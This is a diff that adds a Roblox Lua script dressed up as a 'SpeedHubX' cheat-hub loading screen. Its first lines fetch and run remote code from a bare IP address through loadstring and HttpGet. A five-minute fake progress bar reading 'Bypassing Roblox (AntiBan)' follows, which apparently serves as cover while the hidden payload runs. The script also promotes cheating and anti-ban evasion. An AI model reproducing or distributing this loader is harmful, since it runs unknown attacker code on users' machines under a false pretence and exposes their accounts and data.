@@ -1,0 +1,161 @@
+ID="eb6e7937-55e8-4508-9ec1-d618c54e3256";
+loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()
+--// SpeedHubX Loading Screen (5 min bar, Fast Subtitle Animation) //-- 
+
+local TweenService = game:GetService("TweenService")
+
+-- ScreenGui
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "SpeedHubXLoading"
+screenGui.Parent = game.CoreGui
+
+-- Main Frame
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 450, 0, 230)
+frame.Position = UDim2.new(0.5, -225, 0.5, -115)
+frame.BackgroundColor3 = Color3.fromRGB(15, 15, 15)
+frame.BackgroundTransparency = 0.3
+frame.BorderSizePixel = 0
+frame.Parent = screenGui
+
+-- Neon Red Border
+local stroke = Instance.new("UIStroke")
+stroke.Color = Color3.fromRGB(255, 0, 0)
+stroke.Thickness = 2
+stroke.Parent = frame
+
+-- Gradient Background
+local gradient = Instance.new("UIGradient")
+gradient.Color = ColorSequence.new{
+	ColorSequenceKeypoint.new(0, Color3.fromRGB(25, 25, 25)),
+	ColorSequenceKeypoint.new(1, Color3.fromRGB(0, 0, 0))
+}
+gradient.Rotation = 90
+gradient.Parent = frame
+
+-- Title
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 60)
+title.Position = UDim2.new(0, 0, 0, 0)
+title.BackgroundTransparency = 1
+title.Text = "⚡ SpeedHubX ⚡"
+title.TextColor3 = Color3.fromRGB(255, 0, 0)
+title.TextStrokeTransparency = 0.3
+title.TextSize = 34
+title.Font = Enum.Font.FredokaOne
+title.Parent = frame
+
+-- Blink animation for title
+task.spawn(function()
+	while screenGui.Parent do
+		local fadeOut = TweenService:Create(title, TweenInfo.new(0.6), {TextTransparency = 0.4, TextStrokeTransparency = 0.7})
+		fadeOut:Play() fadeOut.Completed:Wait()
+		local fadeIn = TweenService:Create(title, TweenInfo.new(0.6), {TextTransparency = 0, TextStrokeTransparency = 0.2})
+		fadeIn:Play() fadeIn.Completed:Wait()
+	end
+end)
+
+-- Loading Bar Background
+local barBg = Instance.new("Frame")
+barBg.Size = UDim2.new(0.9, 0, 0, 35)
+barBg.Position = UDim2.new(0.05, 0, 0.5, -20)
+barBg.BackgroundColor3 = Color3.fromRGB(40, 0, 0)
+barBg.BackgroundTransparency = 0.2
+barBg.BorderSizePixel = 0
+barBg.Parent = frame
+
+local barStroke = Instance.new("UIStroke")
+barStroke.Color = Color3.fromRGB(255, 0, 0)
+barStroke.Thickness = 2
+barStroke.Parent = barBg
+
+-- Loading Bar Fill
+local barFill = Instance.new("Frame")
+barFill.Size = UDim2.new(0, 0, 1, 0)
+barFill.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+barFill.BorderSizePixel = 0
+barFill.Parent = barBg
+
+local barGradient = Instance.new("UIGradient")
+barGradient.Color = ColorSequence.new{
+	ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 0, 0)),
+	ColorSequenceKeypoint.new(1, Color3.fromRGB(150, 0, 0))
+}
+barGradient.Parent = barFill
+
+-- Bar Glow
+local barStrokeGlow = Instance.new("UIStroke")
+barStrokeGlow.Color = Color3.fromRGB(255, 0, 0)
+barStrokeGlow.Thickness = 4
+barStrokeGlow.Transparency = 0.4
+barStrokeGlow.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+barStrokeGlow.Parent = barFill
+
+-- Glow Animation
+task.spawn(function()
+	while screenGui.Parent do
+		local glowOut = TweenService:Create(barStrokeGlow, TweenInfo.new(0.8), {Transparency = 0.8, Thickness = 2})
+		glowOut:Play() glowOut.Completed:Wait()
+		local glowIn = TweenService:Create(barStrokeGlow, TweenInfo.new(0.8), {Transparency = 0.3, Thickness = 5})
+		glowIn:Play() glowIn.Completed:Wait()
+	end
+end)
+
+-- Percent Text
+local percentText = Instance.new("TextLabel")
+percentText.Size = UDim2.new(1, 0, 1, 0)
+percentText.BackgroundTransparency = 1
+percentText.Text = "0%"
+percentText.TextColor3 = Color3.fromRGB(255, 255, 255)
+percentText.TextStrokeTransparency = 0.2
+percentText.TextSize = 20
+percentText.Font = Enum.Font.FredokaOne
+percentText.Parent = barBg
+
+-- Subtitle (Bypassing Roblox AntiBan + fast blinking dots)
+local subtitle = Instance.new("TextLabel")
+subtitle.Size = UDim2.new(1, 0, 0, 25)
+subtitle.Position = UDim2.new(0, 0, 0.7, 10)
+subtitle.BackgroundTransparency = 1
+subtitle.Text = "Bypassing Roblox (AntiBan)"
+subtitle.TextColor3 = Color3.fromRGB(200, 200, 200)
+subtitle.TextSize = 12
+subtitle.Font = Enum.Font.FredokaOne
+subtitle.Parent = frame
+
+task.spawn(function()
+	local dots = 0
+	while screenGui.Parent do
+		dots = (dots % 3) + 1
+		subtitle.Text = "Bypassing Roblox (AntiBan)" .. string.rep(".", dots)
+		wait(0.2) -- mas mabilis ang blink
+	end
+end)
+
+-- Warning
+local warning = Instance.new("TextLabel")
+warning.Size = UDim2.new(1, 0, 0, 45)
+warning.Position = UDim2.new(0, 0, 1, -45)
+warning.BackgroundTransparency = 1
+warning.Text = "⚠️ Use it in Codex Executor if you don’t want to get banned ⚠️\n⚠️ Don’t use it on Private Server or Full Server ⚠️"
+warning.TextColor3 = Color3.fromRGB(255, 50, 50)
+warning.TextStrokeTransparency = 0.2
+warning.TextSize = 14
+warning.Font = Enum.Font.FredokaOne
+warning.TextWrapped = true
+warning.Parent = frame
+
+-- Loading Logic (5 minutes = 300s)
+local totalTime = 300
+for i = 1, totalTime do
+	local percent = math.floor((i / totalTime) * 100)
+	barFill.Size = UDim2.new(i / totalTime, 0, 1, 0)
+	percentText.Text = percent .. "%"
+	wait(1)
+end
+
+-- Done Loading
+percentText.Text = "✅ Successfully Loaded!"
+subtitle.Text = ""
+wait(2)
+screenGui:Destroy()
